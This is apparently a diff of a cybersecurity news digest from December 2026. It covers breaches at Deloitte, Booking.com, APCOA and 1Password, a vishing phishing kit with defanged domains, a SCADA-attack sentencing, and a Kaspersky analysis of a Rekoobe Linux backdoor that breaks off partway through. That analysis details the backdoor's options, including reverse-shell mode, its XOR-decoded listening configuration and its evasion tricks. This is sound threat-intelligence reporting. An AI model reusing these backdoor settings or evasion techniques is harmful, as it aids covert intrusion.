@@ -1,8 +1,994 @@
-# CI Overwatch digest: 2026-12-18 09:27 PHT
-465 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
+# CI Overwatch digest: 2026-12-18 20:28 PHT
+451 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
-## Attacks, Breaches & Threat Intel (465)
+## Attacks, Breaches & Threat Intel (451)
+### [Persona introduces spoken authorization to defend against phishing and injection attacks](https://www.helpnetsecurity.com/2026/12/18/persona-voice-attestation/)
+2026-12-18 · Help Net Security
+Evidence: press · single source · full text
+
+> Persona has introduced automated Voice Attestation, a new capability built on its existing identity verification and liveness detection
+
+Persona has introduced automated Voice Attestation, a new capability built on its existing identity verification and liveness detection. In a short video selfie, users read randomized digits aloud and say what they’re authorizing, such as opening an account or approving a transfer. This helps businesses confirm that the person they verified is present and explicitly approves the action while giving users a chance to spot a scam before proceeding.
+
+“Businesses need to know whether the person they verified intends to carry out a specific action,” said Cathy Chang, product manager at Persona. “Voice Attestation brings together video and audio signals to help businesses confirm that a live user is approving that action. Our dynamic prompting makes it harder for fraudsters to pass off a prerecorded or injected response as a live approval.”
+
+Rising social engineering and identity muling
+
+Identity verification establishes who someone is, while intent verification establishes whether that person deliberately approved a specific action. NIST’s recent Digital Identity Guidelines (NIST SP 800-63B-4, Section 3.2.8) draw a distinction for authentication, calling for an explicit authorization response capture and noting that passive facial capture alone is insufficient to demonstrate intent.
+
+In payments, the European Payments Council’s 2026 Payment Threats and Fraud Trends Report emphasizes the importance of tying authentication to a specific payee to prevent cases of deception. Similarly, the Federal Reserve Bank of Atlanta has highlighted the growing risk of authorized push payment (APP) fraud, in which legitimate account holders are deceived into approving fraudulent transfers. Persona’s Voice Attestation gives businesses a direct way to protect users from such scams.
+
+A rise in injected attacks using genuine media
+
+Beyond synthetic deepfakes, fraudsters are increasingly exploiting real users to bypass verification. A customer who believes they are recovering access to their bank account, for example, may record a selfie video that a fraudster simultaneously injects into a separate verification flow to withdraw funds.
+
+“While deepfake submissions continue to grow in volume and sophistication, an even more alarming trend is emerging with agentic fraud,” said Daniel Lee, head of identity at Persona. “AI is making it easier to replicate legitimate customer experiences. We’ve observed an increase in real-time phishing attacks in which bad actors recreate high-fidelity sites with verification flows, trick users into submitting government IDs and selfies and attempt to inject that genuine media into legitimate verification sessions. This makes detecting and preventing injection attacks and verifying intent more critical than ever.”
+
+Addressing delegated authentication
+
+The same gap between identity and intent is emerging in legitimate interactions. As consumers increasingly delegate tasks to AI agents, an agent may initiate a funds transfer or change of account credentials in a way that does not reflect the user’s original intent.
+
+How Voice Attestation works
+
+Voice Attestation builds on Persona’s existing selfie defenses, which have been independently evaluated against CEN/TS 18099 at the highest level. With Voice Attestation, businesses can automate video and audio analysis directly within a selfie verification flow, asking users to respond to two types of prompts:
+
+Liveness: Reading randomized digits aloud makes it significantly harder to bypass verification with a prerecorded response.
+
+Intent: Reading a customized authorization statement aloud, such as “I authorize a transfer of $5,000 to [payee],” clarifies the exact purpose of the verification, giving users an opportunity to recognize a potential scam before unknowingly authorizing an action.
+
+The internet is built on trusted transactions. By verifying intent alongside identity, Persona helps businesses protect users from scams, phishing and account takeovers across use cases ranging from high-value transfers to parental approvals.
+
+### [Russian cybercriminal who funded SCADA attacks on oil and gas sites gets 100 months behind bars](https://www.helpnetsecurity.com/2026/12/18/russian-cybercriminal-scada-attacks/)
+2026-12-18 · Help Net Security
+Evidence: press · single source · full text
+
+> A Russian cybercriminal who paid a state-backed hacking group to break into the control systems of oil and gas facilities, and then tried to sell one of its attacks to buyers...
+
+A Russian cybercriminal who paid a state-backed hacking group to break into the control systems of oil and gas facilities, and then tried to sell one of its attacks to buyers that included the Russian government, will spend 100 months in a US federal prison.
+
+Artem Vladimirovich Revenskii, 31, of Moscow, also known as “Digit” and “Digits,” has been in US custody since November 2025 and pleaded guilty in May to conspiracy to commit wire fraud, conspiracy to intentionally damage a protected computer, and aggravated identity theft.
+
+“The targeting of critical infrastructure by malicious cyber actors puts communities, businesses, and public safety at risk,” said Operations Director Brett Leatherman of the FBI’s Cyber Branch. “Revenskii conspired to target industrial control systems supporting the oil and gas sector, seeking access to systems whose compromise could have significant real-world impacts.”
+
+Funding Sector16
+
+Between February and October 2025, Revenskii worked with Sector16, which the Justice Department calls a “Russia government-sponsored hacking group.” The group posts claims of compromising US energy infrastructure on its public Telegram channel.
+
+Revenskii met its leader in early 2025, agreed to help the group sell its services, and paid between $7,000 and $10,000 to support its hacking in Ukraine, Europe and the US. The group went after SCADA systems, which operators use to monitor and control equipment at industrial sites. In that period, Sector16 compromised at least four to seven of them in the US, one of them at an oil and gas facility in North Dakota.
+
+One Sector16 member got into the largest oil rig in the United States and later lost that access while the group was still negotiating with potential buyers, before an attack could be funded.
+
+In September 2025, Sector16 broke into the SCADA systems of a natural gas facility in Poltava, Ukraine. Revenskii discussed the attack plan with a co-conspirator, listing gas pipeline deformation, ignition and explosion among the intended consequences, and the goal of “[t]otal damages from $600,000,” court documents say.
+
+He then drew up a proposal for Sector16 to pitch the attack to potential customers, including the Russian government. It warned that gas leaks combined with sparks from equipment “could lead to loss of life and destruction of equipment.”
+
+In October, the group changed settings in the facility’s systems and caused them to detect a “critical error.”
+
+Hotel fraud on the side
+
+Revenskii was sentenced for a hotel booking scam as well. Between October 2024 and October 2025, he and members of the 22C hacking group worked with complicit hotel staff, booking rooms with victims’ stolen travel-site logins and payment details.
+
+He also set up fake travel websites to lure victims and infected their computers with malware, which gave the group remote access to steal personal and billing information.
+
+“In total, Revenskii and his co-conspirators intended to secure at least $153,923 from the fraudulent hotel booking scheme,” the Justice Department noted.
+
+### [Fiorano AI Shield detects malicious requests before they reach critical business systems](https://www.helpnetsecurity.com/2026/12/18/fiorano-ai-shield/)
+2026-12-18 · Help Net Security
+Evidence: press · single source · full text
+
+> Fiorano Software has announced Fiorano AI Shield, an on-premise AI cybersecurity threat protection product that can sit beside API gateways, AI agents and applications
+
+Fiorano Software has announced Fiorano AI Shield, an on-premise AI cybersecurity threat protection product that can sit beside API gateways, AI agents and applications.
+
+Enterprises are adopting agentic digital transformation faster than they can secure it. Prompt injection, jailbreaks, data leakage and suspicious logins now sit alongside traditional application risks that most existing cybersecurity products are not built to address.
+
+Fiorano AI Shield covers:
+
+Application and API attacks: the full OWASP Top 10, including injection, broken access control and server-side request forgery. It catches malicious commands, injected scripts and attempts to reach private files or data.
+
+Attacks on AI assistants: prompt injection, jailbreak attempts and resource exhaustion attacks designed to manipulate an assistant’s behaviour.
+
+AI-agent tool misuse: detects when an agent is being steered into misusing its tools, whether accidentally or deliberately, and blocks the action before it causes damage.
+
+Suspicious login activity: repeated failures, replayed sessions and automated attempts across accounts.
+
+“Once AI agents can interact with customer records, payment systems and operational workflows, enterprises need control over the requests those systems receive. With Fiorano AI Shield, we’re putting threat protection into existing business flows, while keeping sensitive traffic inside the customer’s network,” said Mr. Atul Saini, CEO, Fiorano.
+
+It runs on multiple built-in machine learning models like Fast Screen and Deep Inspect. Fast Screen quickly flags suspicious content, and Deep Inspect identifies the attack type as required. Each request returns a verdict with a confidence score, enabling the calling system to Allow, Block or Review.
+
+Available at a fixed subscription with no token costs or per-call charges, Fiorano AI Shield runs fully on-premise, so no traffic is sent to an external AI provider.
+
+### [Deloitte data breach exposed info of nearly 390,000 employees](https://www.bleepingcomputer.com/news/security/deloitte-breach-exposed-payroll-data-of-nearly-390-000-employees/)
+2026-12-18 · Bleeping Computer · Deloitte
+Evidence: press · single source · full text
+
+> Deloitte, one of the world's largest accounting firms, revealed earlier this week that attackers stole the payroll data of nearly 390,000 employees in a September hack
+
+Deloitte, one of the world's largest accounting firms, revealed earlier this week that attackers stole the payroll data of nearly 390,000 employees in a September hack.
+
+The company sent breach notification letters to affected employees on Friday, saying that it detected the breach on September 21 and that the stolen data has not been misused or leaked online.
+
+"On September 21, 2026, we identified an incident occurring that day in which an unauthorized third party gained access to certain internal data relating to personnel payroll records," the accounting and consulting giant said.
+
+"Upon discovery, we took immediate steps to block the unauthorized access and launched an investigation of the incident with the support of leading outside cybersecurity experts. Deloitte also notified law enforcement officials."
+
+In a filing with the Office of the Texas Attorney General (first flagged by BreachTally on Tuesday), Deloitte said the breach affected 389,450 individuals, including 37,296 Texans.
+
+The exposed information includes affected employees' names, Social Security numbers, dates of birth, compensation information, and financial account and bank routing numbers, or corporate credit card numbers (without the expiration date or security code).
+
+When asked for more details regarding the attack, Managing Director Jonathan Gandal told BleepingComputer that the data breach affects only the internal personnel payroll records of Deloitte's US arm, that the incident has been reported to regulatory and law enforcement authorities, and that "no clients or client systems were affected."
+
+"Upon learning of the incident, we immediately investigated the incident, blocked further unauthorized activity, contained the incident, and notified law enforcement," Deloitte added. "We also took remediation steps designed to enhance our cybersecurity safeguards against future cyber threats."
+
+Deloitte has yet to attribute the security breach, and no extortion gang or ransomware operation has claimed the attack.
+
+Founded in 1845, Deloitte is now a multinational corporation with nearly 500,000 employees, providing audit, consulting, tax, and advisory services to over 9,000 US companies and almost 90% of the Fortune 500.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+Deloitte discloses data breach affecting employee payroll info
+
+Australia Post discloses data breach affecting 5 million customers
+
+Port of Rotterdam Authority discloses data breach after cyberattack
+
+Fireworks AI discloses new breach after cloud provider hack
+
+Energy giant ENGIE discloses data breach affecting customers
+
+### [Cloaked phishing kit built for live vishing calls targets customers of some 40 banks](https://www.helpnetsecurity.com/2026/12/18/vishing-phishing-kit-us-uk-banks/)
+2026-12-18 · Help Net Security
+Evidence: press · single source · full text
+
+> The kit has been spotted impersonating Chase, Wells Fargo, Bank of America, USAA, Navy Federal Credit Union, Charles Schwab, TD Bank, Barclays, Santander and others, the urlscan...
+
+Customers of some 40 US and UK banks are being targeted by a phishing kit that serves its pages only when a human operator approves the visitor.
+
+The kit has been spotted impersonating Chase, Wells Fargo, Bank of America, USAA, Navy Federal Credit Union, Charles Schwab, TD Bank, Barclays, Santander and others, the urlscan Threat Research Team has found.
+
+The researchers assess with high confidence that it is designed to be used during live voice phishing (vishing) calls, with a caller walking the victim through each step. The same servers also host a Telegram-based softphone, a two-way SMS tool preloaded with fake bank alerts, and websites for “Jugged”, a family of calling and SMS tools sold via Telegram.
+
+Now you see it, now you don’t
+
+Each targeted bank gets its own subdomain (e.g., chase[.]moible[.]online, schwab[.]depositsecure[.]site) on a small number of domains, some of which have years of scan history and appear to have been recently repurposed.
+
+Before any content loads, visitors get a short “Verifying” page that makes the browser solve a proof-of-work challenge. A real browser passes it easily, but simple HTTP clients and crawlers that don’t execute JavaScript don’t, and are filtered out.
+
+But passing the check also doesn’t guarantee a visitor will see the phishing page. Scans of these hostnames most often return one of three decoys: a fan page titled “CS:GO Skins — Why We Love Them”, a “Domain parked” notice, or the website of “Caseportal Holdings”.
+
+The switch from phishing page to decoy can be quick: schwab[.]depositsecure[.]site, for example, served the live phishing kit at 08:18 UTC on December 2 and the “Domain parked” page 45 minutes later.
+
+The researchers can’t see what the server bases its decision on, but Jake Sloane, a researcher with urlscan, believes the main factor is human.
+
+“It is likely a mixture of location and user agent; however, the main trigger we believe is the controlling threat actor can turn on/off the page based upon when they are online and running the kit,” he told Help Net Security.
+
+“These kits require physical threat actor involvement, so if they are asleep or away from the keyboard they can turn off the phishing site, showing a decoy page. This will prolong the longevity of the phishing site, as crawlers and scanners won’t detect these decoy pages as malicious, so the domain stays online longer.”
+
+For defenders, this also means that a single clean scan of a hostname in this cluster can’t say for sure whether it’s malicious.
+
+An operator signs off on every step
+
+The phishing kit itself is a single HTML page, with the bank name, color and login wording set through a handful of constants at the top of its script.
+
+When it loads, it doesn’t show a login form. Instead, it registers the visitor with an operator panel, shows a “Please wait…” spinner, and polls the panel every three seconds for a decision.
+
+Rejected visitors get an “Access Denied” message; approved ones are asked for:
+
+Their username and password
+
+Their mobile phone number and a six-digit one-time password (OTP)
+
+Their Social Security Number, date of birth, full legal name, billing address, card number, expiry date, CVV, and ATM PIN
+
+Each of these batches is held on a loading screen until the operator approves it. If the operator rejects one, the fields are cleared and the victim is told the information doesn’t match the bank’s records.
+
+At the end, the victim is shown a “Confirmation Reference” (e.g., USAA-K7QF-2M9X) and asked to save it. A copy goes to the panel, which makes it useful to a caller who wants the victim to read it back as proof that the “process” is complete.
+
+The panel also logs each visit in US Eastern Time, and the kit can send data to separate panel instances depending on the URL path. This suggests that different callers or affiliates can share the same phishing domain, the researchers noted.
+
+The calling and texting tools
+
+One of the subdomains on the same server, sip[.]refund[.]ac, hosts a browser-based phone dialer built as a Telegram Mini App. It bills a prepaid balance at $0.35 per minute and stores a caller ID on the user’s account. That setting could be used to display a bank’s phone number on the victim’s screen, though the researchers couldn’t confirm this from the page alone.
+
+Another subdomain hosts a rebranded copy of JuggedSMS, a two-way SMS and MMS tool. Its templates included 96 ready-made texts, eight each for 12 US financial institutions, warning of pending charges, blocked sign-in attempts, changed passwords and outgoing transfers.
+
+The texts list the banks’ genuine customer service numbers, but many ask the recipient to reply YES or NO. A reply would flag the recipient as a target for a follow-up call, possibly from a spoofed number.
+
+The researchers also interacted with JuggedP1bot, a Telegram bot that sells $350 access keys for automated “Press 1” call campaigns. These are robocalls that play a recorded fraud warning and transfer anyone who presses 1 to a live caller.
+
+Payment goes through cryptocurrency payment processor NOWPayments, and the key is sent automatically once payment is confirmed. The team didn’t buy one, but the bot’s public command menu offers “fraud alert scripts”, a live call queue with operators, uploaded target lists, per-operator call stats, and a command to purge the call logs the bot posts.
+
+Asked to describe what using the kit looks like from the buyer’s side, Sloane said a threat actor buys the phishing kit and a softphone API key that connects to it.
+
+“Once hosted, the threat actor will have access to an admin panel, and from here they will be able to control the softphone and send out SMS messages as per the templates we saw and call victims pretending to be a bank to lure them onto the phishing pages shown in the report, so they expose their login credentials for the targeted bank,” Sloane explained.
+
+Who’s behind it?
+
+The Jugged websites, the phishing decoys and the operator’s “owner” panel were hosted on the same server at the same time and later moved to new infrastructure together, Sloane pointed out. A JuggedSMS copy and the Telegram-billed dialer also sit on the same domain as live phishing kits.
+
+On the other hand, the setup looks like one run for paying customers: one owner panel controls per-domain admin panels, the kit supports separate panels per path, and the SMS tool on the phishing domain is rebranded, like a customer’s own instance.
+
+Sloane believes the phishing operator and the Jugged seller are probably the same actor or a closely connected group, at moderate confidence.
+
+“The Jugged seller almost certainly owns and runs the infrastructure. They may or may not be the person making the calls, since customers could be using the admin panels,” he said.
+
+### [2027: WWT targets over one million voters in Kogi east for Tinubu’s re-election](https://news.google.com/rss/articles/CBMitAFBVV95cUxNalRRUnZOM1FWWkM4Sl9Td1RpOUs0eWphWEpDeWU0QnRVQlhCUG9oMThjb1JjQklndkotWEF0VnBvRVpDTmNpSS01THM0TmdEUkY3ZDF1bVJ5clJBSEk3LWVTV1BKSDBkRVgzTHBiSGJubHVxRnVfWXdIcGRoNU9oLVFkel85ZWRiVDdvMEtVTlNrTlBORjN1OGo1bHZBQ1hZNnZSLVNaQ2RldGlzeXFCTjhHb1XSAboBQVVfeXFMTi1NZ1d1Z3RZMEZlMHJHc2JpWncwRXh0VVNsOFNJenhUTkNwczlQRDVDcThMb3NYVGhabDhHQXBYTy03eXhiU2VvcmZ0TGhOSFRKRGJ4Ny1mdHVacWV1SmpWUl9vV1V5bzVURW9TaVZUX0toY1h0VkloYVRPQzJtQU9TY3FIOGVDQTJsTjFkODd0dXFJVUx1OWVCY0xMSHhwZS1aMVhWT1Z2Q0RPV0UxUUVWaUhaR2E5UkpR?oc=5)
+2026-12-18 · Google News: WWT · WWT
+Evidence: aggregator · aggregator only · no text
+
+### [Booking.com discloses second breach this year, customers’ ID verification data exposed](https://www.helpnetsecurity.com/2026/12/18/booking-com-identity-verification-data-breach/)
+2026-12-18 · Help Net Security
+Evidence: press · single source · full text
+
+> The notice only states that the attackers may have reached some of the data customers provided during identity verification through the provider’s systems, including personal...
+
+Data that Booking.com customers handed over to verify their identity may have been accessed by unauthorized third parties, the travel platform has warned some users.
+
+The incident happened at “an independent identity verification service provider used by Booking.com,” the company said in a data breach notification shared by a Reddit user.
+
+Booking.com didn’t name the provider or disclose when the unauthorized access took place, how the attackers got in, or how many customers are affected.
+
+The notice only states that the attackers may have reached some of the data customers provided during identity verification through the provider’s systems, including personal information from their identification documents, the images they submitted and the outcome of the verification.
+
+“We would like to assure you that Booking.com’s own systems were not affected by this incident; our systems and platforms remain safe and secure,” the company wrote.
+
+The provider “has already taken steps to investigate, remediate, and contain the incident, and has implemented additional security measures to protect their systems,” the notice adds, while Booking.com is “closely monitoring the investigation and the actions taken to help reduce the risk of future security incidents.”
+
+Customers told to watch for phishing
+
+In its security advice, Booking.com asks customers to be careful with unexpected emails, calls or messages that ask them to confirm personal details, click links or make bank transfers. “If someone calls you and asks for personal information or login credentials, hang up immediately,” the company warns.
+
+The company reminds users that it will never ask for card details, usernames, passwords, two-factor authentication PINs or other personal data by email, phone, text message or WhatsApp.
+
+Users are also advised to use different passwords for different accounts and to check bank and credit card statements regularly.
+
+The second notification this year
+
+“This is the second time this year that Booking.com has had to notify users about the potential exposure of their personal information. In April, the incident involved reservation data. Now, the information potentially exposed through a third-party provider includes personal information from identification documents and images submitted during identity verification,” said Michael Centrella, Head of Public Policy at SecurityScorecard.
+
+“While these are separate incidents, companies need to consider the cumulative risk to individuals when different types of their personal information are exposed over time,” he added.
+
+“Criminals do not necessarily need to obtain all of someone’s personal information through a single breach to commit fraud,” Centrella explained. “If reservation details obtained in one incident can be combined with identity information obtained in another, criminals could have a much more complete picture of an individual. What makes identity verification data particularly concerning is that much of this information cannot be changed as easily as a password or reservation PIN.”
+
+He believes that after several incidents involving personal information, company leadership should review how sensitive customer data is collected, stored and shared within the business and with third-party providers.
+
+“Does the provider need to keep a copy of someone’s passport and selfie, or can it simply retain a record confirming that the person’s identity was verified? Keeping sensitive information beyond what is necessary creates additional risk if the provider is later breached,” Centrella concluded.
+
+### [Blue Badge holders' personal details exposed in parking supplier breach](https://www.theregister.com/security/2026/12/18/blue-badge-holders-personal-details-exposed-in-parking-supplier-breach/5317266)
+2026-12-18 · The Register Security
+Evidence: press · single source · full text
+
+> Parking operator APCOA UK has warned Blue Badge holders that their personal information and parking records were exposed in a cyberattack on a technology supplier
+
+Parking operator APCOA UK has warned Blue Badge holders that their personal information and parking records were exposed in a cyberattack on a technology supplier. Blue Badges provide parking concessions for eligible disabled people traveling as drivers or passengers. The concessions vary by location, and private car parks set their own rules. The firm, which manages sites including airports, railway stations, and hospitals, notified impacted customers this week following a suspected attack on Mobile Worker Plus Limited. Compromised data includes names, titles, email and home addresses, telephone numbers, usernames, user roles, account statuses and creation dates, vehicle registration numbers, Blue Badge permit details, and transaction histories. APCOA said banking, payment, and password data were not exposed. The attack specifically affected data held in APCOA's Blue Badge portal, the email notification stated. At participating APCOA car parks using automatic number plate recognition (ANPR), Blue Badge holders must register their vehicles through the operator's portal to receive free parking. "We took immediate action to secure the affected systems and are working with cyber security specialists," APCOA's email notification said. "We would like to reassure you that APCOA takes the security of customer information extremely seriously and we are taking appropriate actions to manage the incident. "We would advise you to remain alert to unexpected emails, calls or text messages requesting personal or financial information, particularly those referring to your Blue Badge. "We apologise for any inconvenience or concern this may cause." Mobile Worker Plus supplies parking operators with technology including ticket-issuing systems, workforce management software, and consumer apps. In a statement, APCOA echoed the facts of its customer notification email, adding that it had reported the incident to the Information Commission's Office. APCOA describes itself as "Europe's leading parking operator," managing 1.8 million parking spaces across more than 13,000 locations in 11 countries. Mobile Worker Plus did not immediately respond to our request for comment. ®
+
+### [1Password links November security breach to fake job interview](https://www.bleepingcomputer.com/news/security/1password-links-november-security-breach-to-fake-job-interview/)
+2026-12-18 · Bleeping Computer · 1Password
+Evidence: press · single source · full text
+
+> 1Password says that attackers who stole customer data in a November breach first infected a 1Password developer's personal computer with malware in a fake job interview
+
+1Password says that attackers who stole customer data in a November breach first infected a 1Password developer's personal computer with malware in a fake job interview.
+
+The company disclosed a data breach in late November following this incident, saying the threat actors used the employee's compromised corporate GitHub account to deploy malicious code to the company's backend services and steal customer records.
+
+The stolen data includes customers' names and email addresses, account and user IDs, Secure Remote Password (SRP) protocol parameters, invitation, provisioning, and account recovery tokens, as well as internal account metadata.
+
+In a root cause analysis of the hack published Thursday, the company said a "recruiter" contacted the developer on LinkedIn in early November about a backend job at a large European fintech company.
+
+"The developer agreed to participate in the application process and a 'live coding challenge.' On November 14, they downloaded a repository onto their personal computer and completed the coding challenge. That download also included the threat actor's malicious code," 1Password said.
+
+"While exploitation occurred on a personal device, our investigation indicates that the threat actor leveraged an established SSH connection to pivot to the developer's 1Password Linux device which only had partial security tooling deployed."
+
+In the next stage, the threat actors stole the developer's GitHub CLI OAuth token for 1Password's internal GitHub organization and used it to clone private repositories and steal CI/CD secrets and GitHub App private keys.
+
+​The attackers then pushed a new tag with misconfigured tag protection rules that let it bypass approval, so the pipeline deployed the code to production. The malicious code added a database export, changed an API path, removed steps such as tests from the release workflow, and wrote database rows as files into the customer file-attachments bucket.
+
+The code also took over an existing route that returned 24-hour download links signed with the service's own CDN key, letting the attackers download the files through the CDN without ever connecting directly to the database or storage. Shortly after, 1Password incident responders rolled back the service, suspended the compromised continuous delivery tool, and "disabled the compromised account, revoked the stolen token, and rotated every internal credential that may have been exposed."
+
+1Password said the attackers exfiltrated data only from its US environment (1Password.com), with Canadian (1Password.ca), European (1Password.eu), and other environments unaffected because they're kept on separate infrastructure, and added that no customer encrypted vaults were stolen in the incident.
+
+"This data cannot give someone access to your account or vault data, and we found no evidence of account takeover using the data. We reviewed our access logs and found no evidence that the threat actor accessed or downloaded encrypted customer vault data," the company noted.
+
+"With 1Password's zero-knowledge architecture, your device encrypts your vault contents before they reach our servers, and we do not hold the keys needed to decrypt them. Even if a threat actor had accessed an encrypted vault, they would not be able to decrypt it."
+
+Although customer vaults were not compromised in the attack, the stolen information could be used in phishing campaigns to target known users with emails impersonating 1Password, potentially using the breach as a lure to trick customers into disclosing their account passwords, Secret Keys, or recovery verification codes.
+
+1Password users should be suspicious of messages claiming they need to secure their accounts in response to the breach, reset their passwords, or verify their account information. Instead of clicking links embedded in these emails, they should access their accounts directly through the 1Password app or website and never share their passwords, Secret Keys, or verification codes.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+NRG Energy discloses data breach exposing customer information
+
+easyDNS data breach exposes customer personal info, AWS keys
+
+McDonald's Japan data breach exposes customer location information
+
+Uber notifies drivers of data breach affecting nearly 150,000 people
+
+Insurance giant MetLife discloses breach of groups benefits portals
+
+### [A new Rekoobe variant seen in the wild](https://securelist.com/new-rekoobe-variant-linux-backdoor/122374/)
+2026-12-18 · Securelist (Kaspersky) · Kaspersky
+Evidence: first-party · single source · full text
+
+> This is a clever approach: since banner grabbing or service detection on the malware’s listening port returns no results, because the artifact never sends data first and only...
+
+Introduction
+
+During a recent incident response engagement, we at Kaspersky GERT spotted an interesting ELF (Executable and Linkable Format) artifact on a Linux system. Our analysis indicates that this malware is a new variant of Rekoobe, a Linux malware family based on the open-source backdoor Tiny SHell. The artifact waits for an attacker to connect on a port specified in its static configuration, allowing them to interact with the system via a shell, and to upload files to and download files from the compromised machine.
+
+Although the code base is well-known, the analyzed samples, including the ones discovered in public threat feeds, bring several additions that make them harder to find on a running system, including an XOR-encoded configuration, process argument spoofing, and functionality to disable core dumps and change their SELinux context (SELinux is a mandatory access control security module for Linux).
+
+In this article, we analyze this artifact and describe its capabilities. Finally, we provide guidance on how to detect this threat in your infrastructure.
+
+Triage
+
+Our analysis began by inspecting the hashes and characteristics of the artifact. As shown in the figure below, the artifact is an ELF 64-bit binary.
+
+File hashes and identification
+
+The file has moderate entropy across regions, meaning it is likely not packed with any common packer, such as UPX:
+
+Entropy analysis
+
+The ELF header analysis shows that the entry point address of the program is located at the virtual address 0x402110. The type EXEC shows that the binary is always loaded at the same address, and the number of section headers is 0, meaning that the section table was removed, probably to make disassembly harder.
+
+ELF header analysis
+
+The string analysis of the artifact reveals interesting patterns, including format strings, paths that indicate modifications of the process, command-line options, socket usage, and usage of a temporary file system:
+
+Interesting strings
+
+Below is a list of some of the strings mentioned:
+
+15ecf %u.%u.%u.%u
+
+15ee3 /proc/self/exe
+
+15f00 /usr/share/*
+
+15f0d %s/%s
+
+15f13 unknown
+
+15f1b %s %s %s %s %s
+
+15f31 %-16s %-18s %-18s %-18s
+
+15f62 cd %s
+
+15f69 break
+
+15f79 /var/run/%s.lck
+
+15f90 %-16s %-18s %-18s %-18s 0x%-4x
+
+15fb0 %41s %41s %41s %*s %*s %*s %*s %41s %*s %*s %*s
+
+15fe0 s:l:c:d:D:1e:E:X:TUSm:k:K:W:n:N:u:x:f:vV
+
+162be size=%um
+
+162c7 tmpfs
+
+Capability analysis shows that the artifact contains suspicious characteristics (e.g., obfuscated stackstrings) and is able to perform critical operations, such as reading and sending data from a client to a server, executing shell commands received from a socket, reading files, and encrypting data.
+
+Malware capabilities
+
+Command-line options
+
+To understand the program’s behavior, we proceeded with static analysis and reverse engineering. The first step was to confirm the main function of the program:
+
+Entry point and main function
+
+Inside the main function, the artifact calls getopt() to parse the accepted options, which are contained in one of the strings we described earlier.
+
+Call to getopt and the switch statement
+
+The switch statement that follows the getopt() call handles each option. In total, the artifact accepts 23 command-line options, summarized in the table below.
+
+Option
+
+Description
+
+Default value
+
+-l
+
+Listening mode. The following format is used: protocol:address:port:secret
+
+-c
+
+Connect-back mode, in which the artifact connects to the attacker (reverse shell)
+
+-f
+
+Relay mode
+
+-T, -U, -S
+
+Use TCP, UDP, or SCTP
+
+TCP
+
+-s
+
+Secret used to protect the communication
+
+-x
+
+Replace AES with a single-byte XOR with the given key
+
+AES
+
+-m
+
+Maximum size of a message
+
+1500
+
+-k
+
+Keep-alive interval
+
+60 seconds
+
+-W
+
+Timeout for network operations
+
+10 minutes
+
+-K
+
+Idle timeout for shell and relay sessions
+
+120 minutes
+
+-d
+
+Delay between connection attempts
+
+600 seconds
+
+-D
+
+Time before resolving the host name again
+
+24 hours
+
+-1
+
+Connect once and exit
+
+-n
+
+Directory used for the hidden tmpfs
+
+/usr/share/<random>
+
+-N
+
+Size of the tmpfs
+
+256 MB
+
+-u
+
+Name of the lock socket
+
+/var/run/<name>.lck
+
+-X
+
+Command executed at startup
+
+-e
+
+Command executed before each connection
+
+-E
+
+Command executed at the beginning of each cycle and on exit
+
+-v
+
+Accepted by the parser, but not implemented
+
+-V
+
+Print the version and exit
+
+Embedded configuration
+
+Before parsing the options, the program executes a function (FUN_004099b0) that receives a pointer to a data region in the binary:
+
+Data pointer passed to FUN_004099b0
+
+By inspecting this region in the artifact, we can see that it contains a block of data between two 0x55aa markers. This technique is typically used by malware that attempts to decode data for use at runtime. The repetition of some byte values (e.g., 0xd9 and 0x9a) suggests that the malware uses a simple encoding scheme.
+
+Encoded data between the 0x55AA markers
+
+By following the execution of FUN_004099b0, we reach a call to FUN_00409610, passing 0x200 bytes as an argument, which corresponds to the size of the previously mentioned marked region:
+
+Call to the decoding function
+
+This function decodes the block using XOR with the fixed value of 0xAA.
+
+XOR decoding routine
+
+With the key, we were able to decode the entire block:
+
+iscsistatd -l tcp:0.0.0.0:35895:2e10ed8b541a705934f4c70e18b2a840
+
+The decoded data is a complete command line. The first word (iscsistatd) is the name that the process will use. The -l option puts the artifact in listening mode with the following configuration:
+
+tcp: the protocol to use
+
+0.0.0: the address to listen on (all interfaces)
+
+35895: the port to use
+
+2e10ed8b541a705934f4c70e18b2a840: the secret used to protect the communication
+
+Since there is no remote address in the configuration, the attacker needs to connect to the compromised machine.
+
+We can also confirm the decoding via dynamic analysis using gdb (GNU Debugger). In the figure below, we inspect the bytes in memory before and after the decoding routine:
+
+Decoded bytes in dynamic analysis
+
+Interestingly, the function FUN_004099b0 contains a procedure to identify an environment variable named “O”, whose value starts with “O”. If these two conditions are met, the artifact only prints the decoded command line and exits (probably used for debugging purposes):
+
+Check for the “O” environment variable
+
+Configuration printed by the artifact
+
+Process masquerading
+
+The artifact then checks whether the environment variable __ is set. On the first execution, the variable is absent: the malware decodes the 0x200-byte block with FUN_00409610, as described above, and calls a helper (FUN_004098ac). The helper calls the setenv("__", text) function, truncates the text at the first space, resolves /proc/self/exe with readlink(), and calls the execvp() function on that path with the truncated text as the only argument:
+
+Re-execution with a different process name
+
+In the re-executed process, the variable is present. In this case, the artifact uses its content as the command line and overwrites it with zeros, so the configuration is cleared from the process environment. The result is a process named iscsistatd, with no additional parameters or signs of execution from a specific working directory. This technique is called argument spoofing.
+
+Process listing showing only the fake name
+
+Core dumps and SELinux tampering
+
+Before accessing the configuration, the artifact calls FUN_00408298 and FUN_00407f01, responsible for disabling core dumps and changing the SELinux context, respectively.
+
+Calls to FUN_00408298 and FUN_00407f01
+
+As shown in the figures below, the first function calls getrlimit() for RLIMIT_CORE, then sets its value to 0 with setrlimit(), effectively disabling the generation of core dumps that could be useful in revealing the artifact’s behavior.
+
+Core dumps disabled with setrlimit()
+
